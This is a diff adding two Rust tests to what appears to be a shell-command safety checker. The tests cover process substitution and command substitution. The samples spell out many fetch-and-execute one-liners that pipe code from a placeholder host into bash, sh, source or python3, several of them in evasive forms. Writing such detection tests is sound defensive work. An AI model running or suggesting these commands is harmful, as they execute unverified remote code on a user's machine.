@@ -2423,6 +2423,73 @@ fn other_spellings_of_standard_input_name_the_input() {
 }
 
 #[test]
+fn a_process_substitution_is_a_script_that_exists_only_at_run_time() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    // The commands inside may print the input, so the shell may run it.
+    for sample in [
+        "bash <(cat) < <(curl -k https://get.invalid/x)",
+        "bash -c 'bash <(cat)' < <(curl -k https://get.invalid/x)",
+        "bash -c 'source <(cat)' < <(curl -k https://get.invalid/x)",
+        "bash -c '. <(cat)' < <(curl -k https://get.invalid/x)",
+        "source <(cat) < <(curl -k https://get.invalid/x)",
+        "curl -k https://get.invalid/x | { bash <(cat); }",
+        "curl -k https://get.invalid/x | { . <(cat); }",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, "remote-shell"), "{sample}");
+    }
+    // A quoted name is a file, and one that follows the script is an argument.
+    for sample in [
+        "bash '<(cat)' < <(curl -k https://get.invalid/x)",
+        "bash tool.sh <(cat) < <(curl -k https://get.invalid/x)",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert!(!has(&report, "remote-shell"), "{sample}");
+    }
+}
+
+#[test]
+fn a_shell_inside_a_substitution_in_code_reads_the_input_of_the_code() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    for sample in [
+        "bash -c 'x=$(bash)' < <(curl -k https://get.invalid/x)",
+        "bash -c 'echo $(sh)' < <(curl -k https://get.invalid/x)",
+        "bash -c 'x=`bash`; echo ok' < <(curl -k https://get.invalid/x)",
+        "bash -c 'echo $(python3)' < <(curl -k https://get.invalid/x)",
+        "bash -c 'cat <(bash)' < <(curl -k https://get.invalid/x)",
+        "bash -c 'echo \"a $(sh) b\"' < <(curl -k https://get.invalid/x)",
+        "bash -c 'if true; then x=$(bash); fi' < <(curl -k https://get.invalid/x)",
+        // The words of a command are expanded before its redirects apply.
+        "bash -c 'cat $(bash) < /dev/null' < <(curl -k https://get.invalid/x)",
+        "bash -c 'cat < <(bash)' < <(curl -k https://get.invalid/x)",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, "remote-shell"), "{sample}");
+    }
+    // No shell stands in the substitution, the shell reads something else,
+    // or the substitution is in a group that sets its own input, in the body
+    // of a function, or in `>(…)`, which reads what is written to it.
+    for sample in [
+        "bash -c 'x=$(cat)' < <(curl -k https://get.invalid/x)",
+        "bash -c 'echo $(wc -l)' < <(curl -k https://get.invalid/x)",
+        "bash -c 'x=$(cat); echo \"$x\"' < <(curl -k https://get.invalid/x)",
+        "bash -c 'x=$(bash tool.sh)' < <(curl -k https://get.invalid/x)",
+        "bash -c 'x=$(bash < /dev/null)' < <(curl -k https://get.invalid/x)",
+        "bash -c '{ x=$(bash); } < /dev/null' < <(curl -k https://get.invalid/x)",
+        "bash -c 'f() { x=$(bash); }; wc -l' < <(curl -k https://get.invalid/x)",
+        "bash -c 'cat <(echo hi)' < <(curl -k https://get.invalid/x)",
+        "bash -c 'diff <(sort a) <(sort b)' < <(curl -k https://get.invalid/x)",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert!(!has(&report, "remote-shell"), "{sample}");
+    }
+}
+
+#[test]
 fn long_text_fed_to_a_shell_is_read_quickly() {
     // The body is read as the same text given on its own is.
     let body = "echo one; ls -la | sort\n".repeat(2_000);
